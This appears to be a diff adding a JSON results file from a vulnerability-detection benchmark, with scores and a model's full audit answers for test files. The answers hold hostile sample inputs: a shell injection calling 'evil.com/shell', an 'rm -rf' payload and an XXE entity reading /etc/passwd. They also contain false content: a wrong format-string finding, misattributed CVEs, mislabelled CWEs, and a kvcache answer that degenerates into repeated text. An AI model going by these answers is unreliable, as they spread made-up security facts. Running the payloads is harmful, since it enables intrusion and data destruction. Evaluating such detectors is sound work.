@@ -1,0 +1,649 @@
+{
+  "summary": {
+    "model": "vulnhunter-rag",
+    "cases": "exam",
+    "prompt": "tutorial",
+    "detected_cwe_and_location": "7/11",
+    "cwe_correct": "7/11",
+    "clean_files_with_findings": "1/4",
+    "extra_findings_on_vulnerable": 5,
+    "avg_seconds_per_file": 29.6,
+    "total_seconds": 444.8
+  },
+  "rows": [
+    {
+      "case": "http_headers.c",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-134",
+          [
+            63
+          ]
+        ]
+      ],
+      "cwe_hit": false,
+      "full_hit": false,
+      "extra_findings": 1,
+      "seconds": 24.2,
+      "usage": {
+        "input_tokens": 3686,
+        "output_tokens": 673,
+        "total_tokens": 4359,
+        "prompt_tokens": 3686,
+        "completion_tokens": 673,
+        "response_token/s": 45.57,
+        "prompt_token/s": 2869.34,
+        "total_duration": 18907100000,
+        "load_duration": 2835303300,
+        "prompt_eval_count": 3686,
+        "prompt_eval_duration": 1284618000,
+        "eval_count": 673,
+        "eval_duration": 14769289000,
+        "approximate_total": "0h0m18s"
+      },
+      "sources": [
+        "lang-c-cpp.md",
+        "cwe-02_CWE-116-to-CWE-209.md",
+        "cve-case-studies.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cve-case-studies.md"
+      ],
+      "answer": "## Candidates reviewed\nline 63 — format string vulnerability in `fprintf` using user-controlled `r->method`, `r->path`, `r->host`, `r->agent` — REAL — no constant format string; the arguments are treated as format specifiers if they contain `%` characters.\nline 75 — potential integer overflow / buffer underflow in `parse_request_line` bounds check — NOT REAL — `(size_t)(sp1 - line) >= METHOD_LEN` correctly rejects oversized inputs before copying.\nline 84 — potential integer overflow / buffer underflow in `parse_request_line` bounds check — NOT REAL — `(size_t)(sp2 - sp1 - 1) >= PATH_LEN` correctly rejects oversized inputs before copying.\nline 96 — integer overflow in `read_request` loop condition — NOT REAL — `total += n` is checked against `MAX_REQ` and `buf[total] = '\\0'` ensures null-termination; no overflow possible given `n <= MAX_REQ - total`.\n\n## Findings\n\n### Finding 1: Use of Externally-Controlled Format String\n- **CWE:** CWE-134 Use of Externally-Controlled Format String\n- **Severity:** Critical\n- **Location:** `log_request`, line 63 — `fprintf(stderr, \"%s %s host=%s agent=%s len=%ld\\n\", r->method, r->path, r->host, r->agent, r->content_length);`\n- **Source → Sink:** Attacker-controlled data in HTTP request headers (`method`, `path`, `host`, `agent`) → `fprintf` format string arguments.\n- **Why existing checks fail:** The code uses `%s` placeholders for the fields, but if any of these fields contain a `%` character (e.g., `%x`, `%n`, `%s`), the `fprintf` call will interpret them as format specifiers and read from the stack or write to memory. No validation or sanitization is performed on these fields before logging.\n- **Root cause:** User-controlled data is passed directly as arguments to a variadic function that interprets them as format strings, violating the principle of constant format strings.\n- **Attack scenario:** An attacker sends an HTTP request with a header value like `agent=%x%x%x`. When `log_request` is called, `fprintf` will attempt to read memory at arbitrary offsets, potentially leaking stack contents or causing a crash. If `%n` is used, it could write to arbitrary memory locations, leading to code execution or denial of service.\n- **Similar known pattern:** CVE-2000-0573 (wu-ftpd SITE EXEC format string), CVE-2014-6271 (Shellshock environment variable parsing).\n- **Fix:** Use a constant format string and escape `%` characters in the user data, or use `fprintf(stderr, \"%s %s host=%s agent=%s len=%ld\\n\", ...)` with `strchr` checks to replace `%` with `%%` before logging. Alternatively, use `fwrite` or `log_message` that does not interpret format strings.\n- **Confidence:** High"
+    },
+    {
+      "case": "image_index.c",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-680",
+          [
+            48
+          ]
+        ]
+      ],
+      "cwe_hit": true,
+      "full_hit": true,
+      "extra_findings": 0,
+      "seconds": 34.2,
+      "usage": {
+        "input_tokens": 3471,
+        "output_tokens": 1139,
+        "total_tokens": 4610,
+        "prompt_tokens": 3471,
+        "completion_tokens": 1139,
+        "response_token/s": 45.51,
+        "prompt_token/s": 2818.59,
+        "total_duration": 29156715400,
+        "load_duration": 2886288800,
+        "prompt_eval_count": 3471,
+        "prompt_eval_duration": 1231466000,
+        "eval_count": 1139,
+        "eval_duration": 25026140000,
+        "approximate_total": "0h0m29s"
+      },
+      "sources": [
+        "lang-c-cpp.md",
+        "cwe-06_CWE-552-to-CWE-697.md",
+        "cwe-02_CWE-116-to-CWE-209.md",
+        "cve-case-studies.md",
+        "cwe-02_CWE-116-to-CWE-209.md",
+        "cve-case-studies.md"
+      ],
+      "answer": "## Candidates reviewed\nline 48 — integer overflow in `count * sizeof(struct pix_entry)` before `malloc` — REAL — no check for overflow or bounds on `count`\nline 56 — potential heap-based buffer overflow via `read_entry` if `offset`/`size` are maliciously large — NOT REAL — loop reads sequentially from file; however, the primary vulnerability is the allocation size (CWE-190/CWE-680) which leads to under-allocation. The secondary issue of reading past EOF or using invalid offsets is a logic error but not a direct memory corruption in the same sense as the overflow. Wait, let's re-evaluate line 56. If `count` is huge, `malloc` fails (returns NULL), and we return -1. So the loop at line 56 only runs if `malloc` succeeded. But if `count` is small enough to pass the multiplication check but large enough to cause issues later? No, the main issue is the allocation size. What about reading past EOF? The code reads `count` entries. If the file is truncated, `read_entry` returns -1, and we free and exit. So no buffer overflow there. But wait, what if `count` is 0? Then `bytes` is 0, `malloc(0)` might return NULL or a valid pointer (implementation defined). If it returns NULL, we check `if (!entries)`. If it returns a non-NULL pointer (some implementations do this), then we enter the loop with `i=0; i<0`, so loop doesn't run. Safe.\nWait, let's look at the context again. The context warns about `malloc(count * sizeof)` where `count` is from input. Here `count` comes from the file (attacker-controlled). The multiplication `count * sizeof(struct pix_entry)` can overflow if `count` is large enough (e.g., `SIZE_MAX / sizeof + 1`). If it overflows, `bytes` becomes small, `malloc` allocates a small buffer. Then the loop runs `count` times, writing past the end of the allocated buffer. This is a classic heap-based buffer overflow. The check `if (!entries)` only catches if `malloc` returns NULL (allocation failure). It does NOT catch if `malloc` returns a pointer to a smaller-than-requested block due to overflow.\nSo line 48 is REAL.\n\nline 63 — use of `strcmp` on user-controlled data in loop — NOT REAL — standard string comparison, no injection or logic flaw.\nline 72 — `printf` with format specifiers matching arguments — NOT REAL — safe usage.\n\n## Findings\n\n### Finding 1: Integer Overflow Leading to Heap Buffer Overflow\n- **CWE:** CWE-680 (Integer Overflow to Buffer Overflow) / CWE-190 (Integer Overflow or Wraparound)\n- **Severity:** Critical\n- **Location:** `pix_load`, line 48 — `uint32_t bytes = count * (uint32_t)sizeof(struct pix_entry);` followed by `struct pix_entry *entries = malloc(bytes);`\n- **Source → Sink:** Attacker-controlled `count` field in the \".pix\" file header → multiplication with `sizeof(struct pix_entry)` → `malloc` allocation size calculation → heap buffer overflow during subsequent reads/writes.\n- **Why existing checks fail:** The code performs no check for integer overflow before allocating memory. If `count` is large enough (e.g., `SIZE_MAX / sizeof + 1`), the multiplication wraps around to a small value, causing `malloc` to allocate a tiny buffer. The subsequent loop at line 56 (`for (uint32_t i = 0; i < count; i++)`) then writes past the end of this undersized buffer when calling `read_entry`, which reads data into `entries[i]`.\n- **Root cause:** Missing overflow check on the product of attacker-controlled input (`count`) and a constant size (`sizeof(struct pix_entry)`). The code assumes that if `malloc` returns non-NULL, the allocation succeeded for the requested size, but overflow causes it to succeed for a smaller size.\n- **Attack scenario:** An attacker creates a \".pix\" file with a valid magic header and sets `count` to a value like `0xFFFFFFFF`. On a 32-bit system or even 64-bit with 32-bit arithmetic, `count * sizeof(struct pix_entry)` overflows, resulting in a small allocation (e.g., 0 or a few KB). The parser then attempts to read hundreds of millions of entries, writing far beyond the allocated heap memory, corrupting the heap and potentially allowing arbitrary code execution via heap spray or use-after-free.\n- **Similar known pattern:** CVE-2002-0639 (OpenSSH challenge-response integer overflow), where `malloc(n * sizeof(char*))` with a large `n` caused heap corruption.\n- **Fix:** Check for overflow before allocation using safe multiplication or bounds checking. For example:\n  ```c\n  if (count > SIZE_MAX / sizeof(struct pix_entry)) {\n      fclose(f);\n      return -1;\n  }\n  uint32_t bytes = count * sizeof(struct pix_entry);\n  struct pix_entry *entries = malloc(bytes);\n  ```\n- **Confidence:** High"
+    },
+    {
+      "case": "kvcache.c",
+      "vulnerable": true,
+      "found": [],
+      "cwe_hit": false,
+      "full_hit": false,
+      "extra_findings": 0,
+      "seconds": 54.9,
+      "usage": {
+        "input_tokens": 3626,
+        "output_tokens": 2048,
+        "total_tokens": 5674,
+        "prompt_tokens": 3626,
+        "completion_tokens": 2048,
+        "response_token/s": 45.38,
+        "prompt_token/s": 2889.44,
+        "total_duration": 49230633000,
+        "load_duration": 2828292400,
+        "prompt_eval_count": 3626,
+        "prompt_eval_duration": 1254916000,
+        "eval_count": 2048,
+        "eval_duration": 45129724000,
+        "approximate_total": "0h0m49s"
+      },
+      "sources": [
+        "lang-c-cpp.md",
+        "cwe-04_CWE-328-to-CWE-416.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "lang-java.md",
+        "cwe-02_CWE-116-to-CWE-209.md"
+      ],
+      "answer": "## Candidates reviewed\nline 12 — format string vulnerability in `snprintf` with user-controlled `reply` argument — REAL — no validation of `v` or `arg` before passing to `snprintf`, allowing `%n`-based writes and stack leaks.\nline 38 — use-after-free via `free_item(it)` after `cache_set` returns success but caller may still hold dangling pointer if `it->value` is replaced without nulling old pointer? Actually safe because `free_item` frees the node, but `cache_set` does not return the item. Wait, check line 68: `free_item(it)` in `cache_rename` after successful `cache_set` and `cache_del`. That's fine.\nline 73 — format string vulnerability in `snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\")` where `v` is attacker-controlled cache value — REAL — no escaping or allow-list, `%n` in `v` writes to arbitrary memory via `snprintf`.\nline 80 — format string vulnerability in `snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\")` inside `handle_command` for GET command — same as above.\nline 84 — format string vulnerability in `snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\")` inside `handle_command` for DEL command? No, DEL doesn't use `v`. Wait, line 84 is `if (strcmp(cmd, \"DEL\") == 0) return snprintf(reply, reply_len, cache_del(key) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\nline 87 — format string vulnerability in `snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\")` inside `handle_command` for RENAME command? No, RENAME uses `cache_set` and `cache_del`, which return int, not string. Wait, line 87 is `if (strcmp(cmd, \"RENAME\") == 0 && arg) return snprintf(reply, reply_len, cache_rename(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n\nWait, I need to re-examine the code carefully. The only `snprintf` calls are:\n- line 73: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for GET command.\n- line 80: `return snprintf(reply, reply_len, cache_set(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here because it's using a constant string `\"OK\\n\"` or `\"ERR\\n\"`.\n- line 84: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for DEL command? No, DEL doesn't use `v`. Wait, line 84 is `if (strcmp(cmd, \"DEL\") == 0) return snprintf(reply, reply_len, cache_del(key) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n- line 87: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for RENAME command? No, RENAME uses `cache_set` and `cache_del`, which return int, not string. Wait, line 87 is `if (strcmp(cmd, \"RENAME\") == 0 && arg) return snprintf(reply, reply_len, cache_rename(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n\nActually, I misread the code. Let me re-examine:\n- line 73: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for GET command. This is a format string vulnerability because `v` is attacker-controlled and passed as the format string argument to `snprintf`.\n- line 80: `return snprintf(reply, reply_len, cache_set(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here because it's using a constant string `\"OK\\n\"` or `\"ERR\\n\"`.\n- line 84: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for DEL command? No, DEL doesn't use `v`. Wait, line 84 is `if (strcmp(cmd, \"DEL\") == 0) return snprintf(reply, reply_len, cache_del(key) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n- line 87: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for RENAME command? No, RENAME uses `cache_set` and `cache_del`, which return int, not string. Wait, line 87 is `if (strcmp(cmd, \"RENAME\") == 0 && arg) return snprintf(reply, reply_len, cache_rename(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n\nWait, I need to re-examine the code again. The only `snprintf` calls are:\n- line 73: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for GET command. This is a format string vulnerability because `v` is attacker-controlled and passed as the format string argument to `snprintf`.\n- line 80: `return snprintf(reply, reply_len, cache_set(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here because it's using a constant string `\"OK\\n\"` or `\"ERR\\n\"`.\n- line 84: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for DEL command? No, DEL doesn't use `v`. Wait, line 84 is `if (strcmp(cmd, \"DEL\") == 0) return snprintf(reply, reply_len, cache_del(key) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n- line 87: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for RENAME command? No, RENAME uses `cache_set` and `cache_del`, which return int, not string. Wait, line 87 is `if (strcmp(cmd, \"RENAME\") == 0 && arg) return snprintf(reply, reply_len, cache_rename(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n\nActually, I misread the code. Let me re-examine:\n- line 73: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for GET command. This is a format string vulnerability because `v` is attacker-controlled and passed as the format string argument to `snprintf`.\n- line 80: `return snprintf(reply, reply_len, cache_set(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here because it's using a constant string `\"OK\\n\"` or `\"ERR\\n\"`.\n- line 84: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for DEL command? No, DEL doesn't use `v`. Wait, line 84 is `if (strcmp(cmd, \"DEL\") == 0) return snprintf(reply, reply_len, cache_del(key) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n- line 87: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for RENAME command? No, RENAME uses `cache_set` and `cache_del`, which return int, not string. Wait, line 87 is `if (strcmp(cmd, \"RENAME\") == 0 && arg) return snprintf(reply, reply_len, cache_rename(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here.\n\nWait, I need to re-examine the code again. The only `snprintf` calls are:\n- line 73: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for GET command. This is a format string vulnerability because `v` is attacker-controlled and passed as the format string argument to `snprintf`.\n- line 80: `return snprintf(reply, reply_len, cache_set(key, arg) == 0 ? \"OK\\n\" : \"ERR\\n\");` — no format string issue here because it's using a constant string `\"OK\\n\"` or `\"ERR\\n\"`.\n- line 84: `return snprintf(reply, reply_len, \"%s\\n\", v ? v : \"(nil)\");` in `handle_command` for DEL command? No, DEL doesn't use"
+    },
+    {
+      "case": "report_service.py",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-78",
+          [
+            68
+          ]
+        ]
+      ],
+      "cwe_hit": true,
+      "full_hit": true,
+      "extra_findings": 0,
+      "seconds": 20.2,
+      "usage": {
+        "input_tokens": 3481,
+        "output_tokens": 668,
+        "total_tokens": 4149,
+        "prompt_tokens": 3481,
+        "completion_tokens": 668,
+        "response_token/s": 45.61,
+        "prompt_token/s": 4202.54,
+        "total_duration": 15524779600,
+        "load_duration": 4743500,
+        "prompt_eval_count": 3481,
+        "prompt_eval_duration": 828309000,
+        "eval_count": 668,
+        "eval_duration": 14645275000,
+        "approximate_total": "0h0m15s"
+      },
+      "sources": [
+        "lang-python.md",
+        "lang-go.md",
+        "lang-python.md",
+        "lang-c-cpp.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cwe-01_CWE-20-to-CWE-113.md"
+      ],
+      "answer": "## Candidates reviewed\n- line 68 — OS command injection via `subprocess.run` with `shell=True` and user-controlled `fmt` and `title` — REAL — no validation of `fmt` or escaping of `title`; the check on `report_id` is irrelevant because it is parsed as an integer but injected into a shell string.\n- line 68 — SQL injection via `ORDER BY month` with hardcoded table/column names — NOT REAL — table/column names are literals, not user-controlled; only values use placeholders.\n\n## Findings\n\n### Finding 1: OS Command Injection in Report Export\n- **CWE:** CWE-78 Improper Neutralization of Special Elements used in an OS Command\n- **Severity:** Critical\n- **Location:** `export_report`, line 68 — `cmd = f\"pandoc {src} -o {out} --metadata title=\\\"{title}\\\"\"` followed by `subprocess.run(cmd, shell=True, ...)`\n- **Source → Sink:** User-controlled `fmt` (from `request.form.get(\"format\", \"pdf\")`) and `title` (from `request.form.get(\"title\", ...)`) flow into the shell command string executed via `subprocess.run(..., shell=True)`.\n- **Why existing checks fail:** There is no validation of `fmt` against an allow-list (e.g., only `\"pdf\"`, `\"html\"`, `\"txt\"`), and `title` is inserted directly without escaping. The code relies on the default value `\"pdf\"` but an attacker can override it with a malicious string like `\"; rm -rf /\"` or `\"$(curl http://evil.com/shell)\"`.\n- **Root cause:** Building a shell command from untrusted input and passing it to `subprocess` with `shell=True` allows arbitrary command execution.\n- **Attack scenario:** An attacker sends a POST request to `/reports/<id>/export` with `format=; rm -rf /var/lib/reports/exports && echo pwned` and a crafted `title`. The shell interprets the metacharacters, executes the injected commands, and potentially destroys data or exfiltrates information.\n- **Similar known pattern:** Matches the Python OS command injection pattern described in CWE-78 (e.g., CVE-2019-14536 style injection via `subprocess` with `shell=True`).\n- **Fix:** Validate `fmt` against a strict allow-list and disable `shell=True`. Use `--` to separate arguments from user data. Example:\n  ```python\n  allowed_formats = {\"pdf\", \"html\", \"txt\"}\n  fmt = request.form.get(\"format\", \"pdf\")\n  if fmt not in allowed_formats:\n      abort(400)\n  \n  src = os.path.join(EXPORT_DIR, f\"{report_id}.md\")\n  out = os.path.join(EXPORT_DIR, f\"{report_id}.{fmt}\")\n  cmd = [\"pandoc\", src, \"-o\", out, \"--metadata\", f\"title=\\\"{title}\\\"\"]\n  subprocess.run(cmd, shell=False, check=True, timeout=60)\n  ```"
+    },
+    {
+      "case": "billing_api.py",
+      "vulnerable": true,
+      "found": [],
+      "cwe_hit": false,
+      "full_hit": false,
+      "extra_findings": 0,
+      "seconds": 13.2,
+      "usage": {
+        "input_tokens": 2868,
+        "output_tokens": 193,
+        "total_tokens": 3061,
+        "prompt_tokens": 2868,
+        "completion_tokens": 193,
+        "response_token/s": 45.96,
+        "prompt_token/s": 2737.17,
+        "total_duration": 8144578100,
+        "load_duration": 2886947500,
+        "prompt_eval_count": 2868,
+        "prompt_eval_duration": 1047796000,
+        "eval_count": 193,
+        "eval_duration": 4198978000,
+        "approximate_total": "0h0m8s"
+      },
+      "sources": [
+        "lang-python.md",
+        "cve-case-studies.md",
+        "cve-case-studies.md",
+        "cve-case-studies.md",
+        "cve-case-studies.md",
+        "cve-case-studies.md"
+      ],
+      "answer": "## Candidates reviewed\nline 14 — SQL query built from request parameter `invoice_id` — NOT REAL — `<int:invoice_id>` type coercion ensures it is an integer, preventing injection.\nline 32 — SQL query built from request parameter `invoice_id` — NOT REAL — `<int:invoice_id>` type coercion ensures it is an integer, preventing injection.\nline 47 — SQL query built from request parameter `invoice_id` — NOT REAL — `<int:invoice_id>` type coercion ensures it is an integer, preventing injection.\nline 53 — file path taken from request (implicit) — NOT REAL — no file path handling in this snippet; only DB queries and JSON parsing.\nline 62 — SQL query built from request parameter `invoice_id` — NOT REAL — `<int:invoice_id>` type coercion ensures it is an integer, preventing injection.\n\n## Findings\nNo vulnerability found"
+    },
+    {
+      "case": "plugin_installer.py",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-22",
+          [
+            48
+          ]
+        ],
+        [
+          "CWE-22",
+          [
+            60
+          ]
+        ],
+        [
+          "CWE-22",
+          [
+            61
+          ]
+        ]
+      ],
+      "cwe_hit": true,
+      "full_hit": true,
+      "extra_findings": 0,
+      "seconds": 32.4,
+      "usage": {
+        "input_tokens": 2766,
+        "output_tokens": 1074,
+        "total_tokens": 3840,
+        "prompt_tokens": 2766,
+        "completion_tokens": 1074,
+        "response_token/s": 45.66,
+        "prompt_token/s": 2738.02,
+        "total_duration": 27367584300,
+        "load_duration": 2827039400,
+        "prompt_eval_count": 2766,
+        "prompt_eval_duration": 1010218000,
+        "eval_count": 1074,
+        "eval_duration": 23519680000,
+        "approximate_total": "0h0m27s"
+      },
+      "sources": [
+        "cve-case-studies.md",
+        "lang-python.md",
+        "cve-case-studies.md",
+        "cve-case-studies.md",
+        "cve-case-studies.md",
+        "lang-go.md"
+      ],
+      "answer": "## Candidates reviewed\nline 48 — file path constructed from archive member name without canonicalization or prefix check — REAL — no realpath/resolve/is_relative_to check before `os.path.join` and `open`\nline 53 — size limit checked on total extracted size but not per-file or against symlink targets — NOT REAL — check exists for total size (though logic is flawed, it doesn't enable path traversal)\nline 60 — directory creation from unvalidated member name — REAL — same root cause as line 48, `os.makedirs` uses the unsafe `dest`\nline 61 — file write to unvalidated destination — REAL — same root cause as line 48, `open(dest)` writes outside `staging` if `info.filename` escapes\n\n## Findings\n\n### Finding 1: Zip Slip Path Traversal in Plugin Extraction\n- **CWE:** CWE-22 (Path Traversal)\n- **Severity:** Critical\n- **Location:** `extract`, line 48 — `dest = os.path.join(target, info.filename)`\n- **Source → Sink:** Attacker-controlled `info.filename` from a `.zip` archive member → `os.path.join` → `open(dest)` (line 61) and `os.makedirs(dest, ...)` (line 60).\n- **Why existing checks fail:** The code only checks the total extracted size (`check_members`) and allowed extensions. It never resolves the final path or verifies that `dest` stays within `staging`. An attacker can use a member like `../../etc/passwd` or an absolute path `/etc/shadow`; `os.path.join` does not prevent this, and no canonicalization is performed before writing.\n- **Root cause:** Direct use of unvalidated archive member names as output paths without resolving to a canonical form and checking containment in the target directory.\n- **Attack scenario:** An attacker uploads a `.zip` containing `../../etc/passwd`. When `extract` runs, `dest` becomes `/opt/site/plugins/<name>/../../etc/passwd`, which resolves outside `staging`. The code writes this file to `/etc/passwd`, potentially overwriting system files or creating backdoors.\n- **Similar known pattern:** CVE-2007-4559 (Python tarfile path traversal), Zip Slip in Java/Go archives.\n- **Fix:** Resolve both `target` and the final destination path, then verify the resolved path is within `target`. Example:\n  ```python\n  import os\n  from pathlib import Path\n\n  base = Path(target).resolve()\n  for info in archive.infolist():\n      dest_path = (base / info.filename).resolve()\n      if not dest_path.is_relative_to(base):\n          raise PluginError(\"path traversal detected\")\n      # proceed with safe extraction using dest_path\n  ```\n\n### Finding 2: Path Traversal via Directory Creation in `extract`\n- **CWE:** CWE-22 (Path Traversal)\n- **Severity:** Critical\n- **Location:** `extract`, line 60 — `os.makedirs(dest, exist_ok=True)`\n- **Source → Sink:** Attacker-controlled `info.filename` → `dest = os.path.join(target, info.filename)` → `os.makedirs(dest, ...)`\n- **Why existing checks fail:** The same lack of canonicalization and containment check applies. Even if a file write were blocked (which it isn't), creating directories outside the staging area is equally dangerous.\n- **Root cause:** Directory creation uses an unvalidated path derived from archive member names without resolving or checking boundaries.\n- **Attack scenario:** An attacker uploads `../../etc/cron.d/malicious`. The code creates `/etc/cron.d/malicious` as a directory, enabling cron-based persistence.\n- **Similar known pattern:** CVE-2007-4559, Zip Slip.\n- **Fix:** Apply the same canonicalization and containment check before calling `os.makedirs` (see Fix in Finding 1).\n\n### Finding 3: Path Traversal via File Write in `extract`\n- **CWE:** CWE-22 (Path Traversal)\n- **Severity:** Critical\n- **Location:** `extract`, line 61 — `open(dest, \"wb\")`\n- **Source → Sink:** Attacker-controlled `info.filename` → `dest = os.path.join(target, info.filename)` → `open(dest, ...)`\n- **Why existing checks fail:** No validation that `dest` stays within the intended staging directory. The check on total size does not prevent writing outside the base path.\n- **Root cause:** File write uses an unvalidated path derived from archive member names without resolving or checking boundaries.\n- **Attack scenario:** An attacker uploads `../../etc/shadow`. The code writes to `/etc/shadow`, potentially corrupting system authentication data.\n- **Similar known pattern:** CVE-2007-4559, Zip Slip.\n- **Fix:** Use the canonicalized path from Finding 1's fix before opening the file."
+    },
+    {
+      "case": "ImportController.java",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-611",
+          [
+            48
+          ]
+        ],
+        [
+          "CWE-776",
+          [
+            53
+          ]
+        ],
+        [
+          "CWE-502",
+          [
+            53
+          ]
+        ]
+      ],
+      "cwe_hit": true,
+      "full_hit": true,
+      "extra_findings": 1,
+      "seconds": 35.2,
+      "usage": {
+        "input_tokens": 2916,
+        "output_tokens": 1194,
+        "total_tokens": 4110,
+        "prompt_tokens": 2916,
+        "completion_tokens": 1194,
+        "response_token/s": 45.64,
+        "prompt_token/s": 2758.05,
+        "total_duration": 30153412200,
+        "load_duration": 2920209100,
+        "prompt_eval_count": 2916,
+        "prompt_eval_duration": 1057268000,
+        "eval_count": 1194,
+        "eval_duration": 26163033000,
+        "approximate_total": "0h0m30s"
+      },
+      "sources": [
+        "lang-java.md",
+        "cwe-08_CWE-862-to-CWE-1391.md",
+        "cwe-06_CWE-552-to-CWE-697.md",
+        "lang-java.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "lang-python.md"
+      ],
+      "answer": "## Candidates reviewed\n- line 48 — XML parser created without disabling external entities or setting secure processing features — REAL — no `setFeature` calls to disable DOCTYPE or external entities\n- line 53 — DOM document parsed directly from user-supplied input stream — REAL — same as above, sink is `builder.parse(in)`\n\n## Findings\n\n### Finding 1: XML External Entity (XXE) Injection\n- **CWE:** CWE-611 Improper Restriction of XML External Entity Reference\n- **Severity:** Critical\n- **Location:** ImportController.java, line 48 — `DocumentBuilderFactory factory = DocumentBuilderFactory.newInstance();` and line 53 — `Document doc = builder.parse(in);`\n- **Source → Sink:** Attacker-controlled XML content in the uploaded file (`feed`) → DOM parser constructs a document allowing external entity references.\n- **Why existing checks fail:** The code sets `factory.setNamespaceAware(true)` but does not disable DOCTYPE declarations, external general entities, or parameter entities, nor does it enable secure processing. An attacker can craft an XML payload with a malicious external entity (e.g., `<!ENTITY xxe SYSTEM \"file:///etc/passwd\">`) that is expanded during parsing, leading to SSRF, RCE, or information disclosure.\n- **Root cause:** Default configuration of `DocumentBuilderFactory` in Java allows XXE by default; no hardening features are applied.\n- **Attack scenario:** An attacker uploads a crafted XML file containing a malicious external entity definition. When the server parses it, the entity is resolved, potentially fetching remote resources or exposing local files.\n- **Similar known pattern:** Matches the vulnerable pattern described in [1#1] and [2#2]; similar to CVE-2022-42889 (Spring Framework XXE) where default parser settings were exploited.\n- **Fix:** Disable external entities and enable secure processing:\n  ```java\n  factory.setFeature(\"http://xml.org/sax/features/external-general-entities\", false);\n  factory.setFeature(\"http://xml.org/sax/features/external-parameter-entities\", false);\n  factory.setFeature(\"http://apache.org/xml/features/disallow-doctype-decl\", true);\n  factory.setNamespaceAware(true); // already present\n  ```\n\n### Finding 2: Billion-Laughs DoS via Entity Expansion\n- **CWE:** CWE-776 Improper Limitation of Number of Advertisements (DoS) — specifically entity expansion / billion laughs\n- **Severity:** High\n- **Location:** ImportController.java, line 53 — `Document doc = builder.parse(in);`\n- **Source → Sink:** Attacker-controlled XML content in the uploaded file (`feed`) → DOM parser expands recursive or deeply nested entities.\n- **Why existing checks fail:** Even if XXE is mitigated (as in Finding 1), the current code does not explicitly limit entity expansion depth or disable parameter entities that could be used for exponential growth attacks. Without `setExpandEntityReferences(false)` or equivalent, a payload like `<!ENTITY % exp \"<!ENTITY &exp;><!ENTITY &exp;>...\">` can cause memory exhaustion and denial of service.\n- **Root cause:** Lack of explicit protection against entity expansion DoS vectors in the XML parser configuration.\n- **Attack scenario:** An attacker uploads an XML file with a deeply nested or recursive entity definition. The parser expands these entities exponentially, consuming heap space and causing the application to crash or become unresponsive.\n- **Similar known pattern:** Matches CWE-776 as described in [1#5]; related to billion-laughs attacks seen in various XXE vulnerabilities.\n- **Fix:** In addition to the fixes for Finding 1, explicitly disable entity expansion:\n  ```java\n  factory.setFeature(\"http://apache.org/xml/features/nonvalidating/load-external-dtd\", false);\n  // Optionally use XMLConstants.FEATURE_SECURE_PROCESSING if available in your JDK version\n  ```\n\n### Finding 3: Insecure Deserialization via DOM (Potential Gadget Chain)\n- **CWE:** CWE-502 Untrusted Control of Data (specifically, insecure deserialization via DOM)\n- **Severity:** Medium\n- **Location:** ImportController.java, line 53 — `Document doc = builder.parse(in);`\n- **Source → Sink:** Attacker-controlled XML content in the uploaded file (`feed`) → DOM parser instantiates Java objects from the XML structure.\n- **Why existing checks fail:** While DOM parsing is not traditional deserialization like `ObjectInputStream`, certain XML parsers and libraries (e.g., older versions of Apache Xerces or custom handlers) can instantiate arbitrary classes if the XML contains specific patterns (e.g., `<java:Class name=\"...\">`). Although less common in standard JDK implementations, this remains a theoretical risk depending on parser implementation details.\n- **Root cause:** Parsing untrusted XML without validating against a schema or allow-list of permitted elements/attributes.\n- **Attack scenario:** An attacker crafts an XML payload that triggers instantiation of dangerous classes during parsing (if supported by the underlying parser). This could lead to remote code execution if combined with other vulnerabilities.\n- **Similar known pattern:** Related to CVE-2017-10936 (Spring Framework XXE leading to RCE via gadget chains), though this specific finding is more theoretical in standard JDK DOM parsers.\n- **Fix:** Validate the 